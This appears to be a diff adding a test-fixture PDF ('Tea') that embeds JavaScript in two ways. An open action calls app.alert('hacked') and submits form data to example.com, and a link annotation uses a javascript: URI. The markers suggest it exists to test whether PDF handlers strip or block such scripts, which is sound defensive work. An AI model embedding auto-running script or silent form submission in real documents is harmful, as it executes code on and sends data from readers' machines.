@@ -1,0 +1,151 @@
+%PDF-1.3
+%‚„œ”
+1 0 obj
+<<
+/PageMode /UseNone
+/Pages 2 0 R
+/Type /Catalog
+/Names <<
+/JavaScript <<
+/Names [ (980bd92a\055c05e\0554da9\055933d\055f4a275d7a0c5) 12 0 R ]
+>>
+>>
+>>
+endobj
+2 0 obj
+<<
+/Count 1
+/Kids [ 3 0 R ]
+/Type /Pages
+>>
+endobj
+3 0 obj
+<<
+/Annots [ 4 0 R 5 0 R ]
+/Contents 6 0 R
+/MediaBox [ 0 0 595.2756 841.8898 ]
+/Parent 2 0 R
+/Resources <<
+/Font 7 0 R
+/ProcSet [ /PDF /Text /ImageB /ImageC /ImageI ]
+>>
+/Rotate 0
+/Trans <<
+>>
+/Type /Page
+>>
+endobj
+4 0 obj
+<<
+/A <<
+/S /URI
+/Type /Action
+/URI (https\072\057\057example\056com\057tea)
+>>
+/Border [ 0 0 0 ]
+/Rect [ 72 515 170 535 ]
+/Subtype /Link
+/Type /Annot
+>>
+endobj
+5 0 obj
+<<
+/A <<
+/S /URI
+/Type /Action
+/URI (javascript\072window\056hacked\0751)
+>>
+/Border [ 0 0 0 ]
+/Rect [ 72 485 170 505 ]
+/Subtype /Link
+/Type /Annot
+>>
+endobj
+6 0 obj
+<<
+/Filter [ /ASCII85Decode /FlateDecode ]
+/Length 422
+>>
+stream
+Gas2E:JZU.&B4*cMKdRiXR%#E34=ZidDSEccNm1_'UC<)p?Odk[A)''^s3G]IW%!Z&_"Y8\*AK<J_PM]/l4C_MCB7#\1=;8(Qe0OQhiee:OlCeeb$>geUoZTLGpO5*_gu8(qgg,CD7j=<bIjHIW3[cqjSDJ4O119m1.1b)i(`&YqmH'7qM&thBIkTRk;12m&.r,VGe4;K&O+Z*W3Oc@/U7[b(;l6XQpf(BJC"Jp*4B@%?uX+DF+K2@X,>.G8%POQIKtc?!qel^\='+8Zi.>@<aMeL0/cS^+r=bj'WKV5.CKm(A$maX<Zhrh>:n0s-fp7/mlN.E`b@6?;Dp/cprs?S^<\73Q`Z.1?D?S.F@.Ukag!KOr8+;M`b7@?3nD:LRKY)Vn02WM.b+U<m_d,db-tVeP?o;WsI*#ph$Ig~>
+endstream
+endobj
+7 0 obj
+<<
+/F1 8 0 R
+/F2 9 0 R
+/F3 10 0 R
+>>
+endobj
+8 0 obj
+<<
+/BaseFont /Helvetica
+/Encoding /WinAnsiEncoding
+/Name /F1
+/Subtype /Type1
+/Type /Font
+>>
+endobj
+9 0 obj
+<<
+/BaseFont /Helvetica-Bold
+/Encoding /WinAnsiEncoding
+/Name /F2
+/Subtype /Type1
+/Type /Font
+>>
+endobj
+10 0 obj
+<<
+/BaseFont /Times-Roman
+/Encoding /WinAnsiEncoding
+/Name /F3
+/Subtype /Type1
+/Type /Font
+>>
+endobj
+11 0 obj
+<<
+/Author (anonymous)
+/CreationDate (D\07220261227153816\05300\04700\047)
+/Creator (anonymous)
+/Keywords ()
+/ModDate (D\07220261227153816\05300\04700\047)
+/Producer (ReportLab PDF Library \055 \050opensource\051)
+/Subject (unspecified)
+/Title (Tea)
+/Trapped /False
+>>
+endobj
+12 0 obj
+<<
+/Type /Action
+/S /JavaScript
+/JS (app\056alert\050\042hacked\042\051\073 this\056submitForm\050\042https\072\057\057example\056com\057js\042\051\073)
+>>
+endobj
+xref
+0 13
+0000000000 65535 f 
+0000000015 00000 n 
+0000000183 00000 n 
+0000000242 00000 n 
+0000000465 00000 n 
+0000000634 00000 n 
+0000000800 00000 n 
+0000001313 00000 n 
+0000001365 00000 n 
+0000001472 00000 n 
+0000001584 00000 n 
+0000001694 00000 n 
+0000001979 00000 n 
+trailer
+<<
+/Size 13
+/Root 1 0 R
+/Info 11 0 R
+/ID [ <fef5c572ead2eaa8e64fdd4210d34db2> <fef5c572ead2eaa8e64fdd4210d34db2> ]
+>>
+startxref
+2151
+%%EOF
